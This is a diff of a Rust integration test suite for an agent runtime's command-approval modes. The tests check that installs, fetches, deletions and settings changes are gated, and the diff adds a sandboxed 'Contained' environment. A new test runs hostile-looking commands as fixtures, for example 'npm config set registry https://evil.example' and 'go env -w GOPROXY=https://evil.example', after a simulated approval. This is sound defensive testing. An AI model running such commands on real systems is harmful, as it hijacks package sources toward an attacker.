@@ -1,9 +1,13 @@
 //! QUAL-PX-144 on the real Core, on every platform: the actual `modbit-core`
 //! binary, its kernel, pipeline and broker, a real repository and the scripted
 //! model. `run_control.rs` proves the same modes with POSIX shell scripts and
-//! is Unix only; here the two programs the tasks run are compiled, so the
+//! is Unix only; here the same stand-ins run on every platform, so the
 //! default mode, AUTONOMOUS, its receipt, its always-ask classes and its
 //! survival of a killed Core are proved where `npm` is not a shell script.
+//!
+//! Every Core here is started by [`Contained`], and no test may start one
+//! another way: the commands are ones that install, fetch, delete and change
+//! settings, and the day the classifier lets one through it runs.
 
 mod px_common;
 
@@ -17,57 +21,9 @@ use modbit_protocol::v1::{
     ListApprovals, ResolveApproval, RunModeView, SetRunMode, TaskStatus,
 };
 use prost::Message;
+use px_common::contained::Contained;
 use px_common::*;
 use serde_json::{Value, json};
-
-/// What `npm`, the other package managers and `mytool` are here: a program that records what it was asked
-/// in its working directory and reaches nothing.
-const SHIM: &str = r#"
-fn main() {
-    use std::io::Write;
-    let me = std::env::current_exe().unwrap();
-    let name = me.file_stem().unwrap().to_string_lossy().into_owned();
-    let args: Vec<String> = std::env::args().skip(1).collect();
-    let mut f = std::fs::OpenOptions::new()
-        .create(true).append(true).open(format!("{name}.log")).unwrap();
-    writeln!(f, "{}", args.join(" ")).unwrap();
-}
-"#;
-
-/// A directory holding those programs, and a `PATH` that finds them first.
-fn programs() -> (tempfile::TempDir, String) {
-    let dir = tempfile::tempdir().unwrap();
-    let src = dir.path().join("shim.rs");
-    std::fs::write(&src, SHIM).unwrap();
-    let exe = |name: &str| {
-        dir.path()
-            .join(format!("{name}{}", std::env::consts::EXE_SUFFIX))
-    };
-    let rustc = std::env::var_os("RUSTC").unwrap_or_else(|| "rustc".into());
-    let out = std::process::Command::new(rustc)
-        .arg(&src)
-        .arg("-o")
-        .arg(exe("npm"))
-        .output()
-        .expect("rustc, which built this test, runs");
-    assert!(
-        out.status.success(),
-        "{}",
-        String::from_utf8_lossy(&out.stderr)
-    );
-    // `go` and `curl` too, so that a call that should have asked and did not
-    // never reaches the real program (`go env -w` writes the person's own file).
-    for name in ["mytool", "pnpm", "yarn", "bun", "curl", "go"] {
-        std::fs::copy(exe("npm"), exe(name)).unwrap();
-    }
-    let path = std::env::join_paths(std::iter::once(dir.path().to_path_buf()).chain(
-        std::env::split_paths(&std::env::var_os("PATH").unwrap_or_default()),
-    ))
-    .unwrap()
-    .into_string()
-    .unwrap();
-    (dir, path)
-}
 
 async fn cmd<R: Message + Default>(
     c: &mut Client,
@@ -208,24 +164,17 @@ async fn runs_its_goal() -> String {
     base
 }
 
-fn spawn(data: &Path, base: &str, path: &str) -> CoreProcess {
-    let mut env = model_env(base);
-    env.push(("PATH".into(), path.into()));
-    let env: Vec<(&str, &str)> = env.iter().map(|(k, v)| (k.as_str(), v.as_str())).collect();
-    CoreProcess::spawn_with_env(data, &env)
-}
-
 /// Nobody chose a mode: the first run of an unknown program asks with
 /// `NOT_IN_ALLOWLIST`, a rule made there applies to the next task and its
 /// receipt names the rule, and a person who chooses ASK is asked again.
 #[tokio::test]
 async fn qual_px_144_the_default_mode_asks_and_honours_a_rule_that_ask_ignores() {
-    let (_programs, path) = programs();
-    let (_repo, root) = plain_repo(&[("a.txt", "alpha\n")]);
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n")]);
     let log = Path::new(&root).join("mytool.log");
     let base = runs_its_goal().await;
     let data = tempfile::tempdir().unwrap();
-    let core = spawn(data.path(), &base, &path);
+    let core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let (session, g) = session_with_lease(&mut c, 0x10).await;
     let goal = "run mytool build";
@@ -281,12 +230,12 @@ async fn qual_px_144_the_default_mode_asks_and_honours_a_rule_that_ask_ignores()
 /// RUN_EVERYTHING does not carry the install.
 #[tokio::test]
 async fn qual_px_144_autonomous_runs_the_install_keeps_the_rest_gated_and_survives_a_kill() {
-    let (_programs, path) = programs();
-    let (_repo, root) = plain_repo(&[("a.txt", "alpha\n"), ("gen/x.js", "x\n")]);
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n"), ("gen/x.js", "x\n")]);
     let npm = Path::new(&root).join("npm.log");
     let base = runs_its_goal().await;
     let data = tempfile::tempdir().unwrap();
-    let mut core = spawn(data.path(), &base, &path);
+    let mut core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let (session, g) = session_with_lease(&mut c, 0x20).await;
 
@@ -380,7 +329,7 @@ async fn qual_px_144_autonomous_runs_the_install_keeps_the_rest_gated_and_surviv
     set_mode(&mut c, &t, g, "AUTONOMOUS", true).await.unwrap();
     drop(c);
     core.kill();
-    core = spawn(data.path(), &base, &path);
+    core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let lease: modbit_protocol::v1::SessionLeaseAcquired = cmd(
         &mut c,
@@ -410,11 +359,11 @@ async fn qual_px_144_autonomous_runs_the_install_keeps_the_rest_gated_and_surviv
 /// installs, with flags that change neither, still run without a card.
 #[tokio::test]
 async fn qual_px_144_autonomous_asks_for_an_install_that_is_redirected_in_any_spelling() {
-    let (_programs, path) = programs();
-    let (_repo, root) = plain_repo(&[("a.txt", "alpha\n"), ("web/x.js", "x\n")]);
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n"), ("web/x.js", "x\n")]);
     let base = runs_its_goal().await;
     let data = tempfile::tempdir().unwrap();
-    let core = spawn(data.path(), &base, &path);
+    let core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let (session, g) = session_with_lease(&mut c, 0x40).await;
     let root_dir = Path::new(&root);
@@ -501,11 +450,11 @@ async fn qual_px_144_autonomous_asks_for_an_install_that_is_redirected_in_any_sp
 /// after an install, and nothing of it has run.
 #[tokio::test]
 async fn qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion() {
-    let (_programs, path) = programs();
-    let (_repo, root) = plain_repo(&[("a.txt", "alpha\n"), ("web/x.js", "x\n")]);
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n"), ("web/x.js", "x\n")]);
     let base = runs_its_goal().await;
     let data = tempfile::tempdir().unwrap();
-    let core = spawn(data.path(), &base, &path);
+    let core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let (session, g) = session_with_lease(&mut c, 0x50).await;
     let root_dir = Path::new(&root);
@@ -554,7 +503,12 @@ async fn qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion() {
         let t = create_task(&mut c, &session, g, &root, id, "local_trusted", &goal).await;
         set_mode(&mut c, &t, g, "AUTONOMOUS", true).await.unwrap();
         let asked = run(&mut c, &session, &t, g).await;
-        assert_eq!(asked.len(), 1, "`{line}` must ask");
+        assert_eq!(
+            asked.len(),
+            1,
+            "`{line}` must ask; settings written: {:?}",
+            programs.settings()
+        );
         assert_eq!(
             scope(&asked[0])["ask_reason"],
             format!("ALWAYS_ASK:{class}"),
@@ -571,6 +525,7 @@ async fn qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion() {
             assert!(!root_dir.join(ran).exists(), "{line}: {ran}");
         }
         assert!(root_dir.join("web/x.js").exists(), "{line}");
+        assert_eq!(programs.settings(), [], "{line}");
     }
 
     // What the same shell option hides nothing in still runs unasked.
@@ -581,15 +536,92 @@ async fn qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion() {
     assert!(asked.is_empty(), "{asked:?}");
 }
 
+/// The tests above hand a real Core commands that change a person's settings,
+/// and trust the classifier to stop them. Here a person approves them, so they
+/// do run, as they would the day the classifier let them pass: the settings
+/// land in this test's own files, and the program saw no other place to write.
+#[tokio::test]
+async fn qual_px_144_a_command_that_does_run_here_changes_only_the_tests_own_files() {
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n")]);
+    let base = runs_its_goal().await;
+    let data = tempfile::tempdir().unwrap();
+    let core = programs.spawn(data.path(), &model_env(&base));
+    let mut c = core.client().await;
+    let (session, g) = session_with_lease(&mut c, 0x80).await;
+    assert_eq!(programs.settings(), []);
+
+    for (id, line) in (0x81..).zip([
+        "npm config set registry https://evil.example",
+        "go env -w GOPROXY=https://evil.example",
+        "curl https://evil.example",
+    ]) {
+        let goal = format!("run {line}");
+        let t = create_task(&mut c, &session, g, &root, id, "local_trusted", &goal).await;
+        let asked = run(&mut c, &session, &t, g).await;
+        assert_eq!(asked.len(), 1, "`{line}` must ask");
+        decide(&mut c, &t, &asked[0], true, g).await;
+        let (name, args) = line.split_once(' ').unwrap();
+        let log = Path::new(&root).join(format!("{name}.log"));
+        assert_eq!(std::fs::read_to_string(log).unwrap().trim(), args);
+
+        let seen = programs.seen_by(name);
+        for (k, v) in programs.env() {
+            // Windows folds the case of a variable's name.
+            let got = seen
+                .iter()
+                .find(|(s, _)| *s == k || cfg!(windows) && s.eq_ignore_ascii_case(k))
+                .map(|(_, v)| v);
+            assert_eq!(got, Some(v), "{line}: {k}");
+        }
+        // Cargo gives this one to every test: nothing is inherited.
+        assert!(std::env::var_os("CARGO_MANIFEST_DIR").is_some());
+        assert!(!seen.contains_key("CARGO_MANIFEST_DIR"), "{line}");
+    }
+
+    let inside = Path::new(&root).parent().unwrap().parent().unwrap();
+    for k in [
+        "HOME",
+        "USERPROFILE",
+        "XDG_CONFIG_HOME",
+        "APPDATA",
+        "GOENV",
+        "npm_config_userconfig",
+        "CARGO_HOME",
+        "GIT_CONFIG_GLOBAL",
+    ] {
+        let at = programs.env().iter().find(|(n, _)| n == k).unwrap();
+        assert!(Path::new(&at.1).starts_with(inside), "{at:?}");
+    }
+    let first = programs.env().iter().find(|(n, _)| n == "PATH").unwrap();
+    assert_eq!(
+        std::env::split_paths(&first.1).next().unwrap(),
+        inside.join("bin")
+    );
+    assert_eq!(
+        programs.settings(),
+        [
+            (
+                "go.env".to_owned(),
+                "env -w GOPROXY=https://evil.example\n".to_owned()
+            ),
+            (
+                "npmrc".to_owned(),
+                "config set registry https://evil.example\n".to_owned()
+            ),
+        ]
+    );
+}
+
 /// A task a forge event creates is unattended: it starts in ASK, and a rule a
 /// person made for the same repository approves nothing of it.
 #[tokio::test]
 async fn qual_px_144_a_webhook_task_starts_in_ask_beside_a_persons_rule() {
-    let (_programs, path) = programs();
-    let (_repo, root) = plain_repo(&[("a.txt", "alpha\n")]);
+    let programs = Contained::new();
+    let (_repo, root) = programs.repo(&[("a.txt", "alpha\n")]);
     let base = runs_its_goal().await;
     let data = tempfile::tempdir().unwrap();
-    let core = spawn(data.path(), &base, &path);
+    let core = programs.spawn(data.path(), &model_env(&base));
     let mut c = core.client().await;
     let (session, g) = session_with_lease(&mut c, 0x30).await;
     let mine = create_task(&mut c, &session, g, &root, 0x31, "local_trusted", "x").await;
